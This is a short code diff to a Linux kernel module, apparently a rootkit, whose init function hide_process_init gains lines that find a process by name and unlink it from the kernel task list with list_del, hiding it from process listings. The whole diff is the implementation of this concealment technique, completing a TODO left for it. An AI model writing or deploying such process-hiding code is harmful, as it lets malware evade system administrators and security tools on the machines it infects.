@@ -14,8 +14,11 @@ static int __init hide_process_init(void) {
     // 遍历所有进程
     for_each_process(task) {
         // TODO: hide target_process
+        if(strcmp(task->comm,target_process)==0){
+            list_del(&task->tasks);
+            break;
+        }
     }
-
     return 0;
 }
 
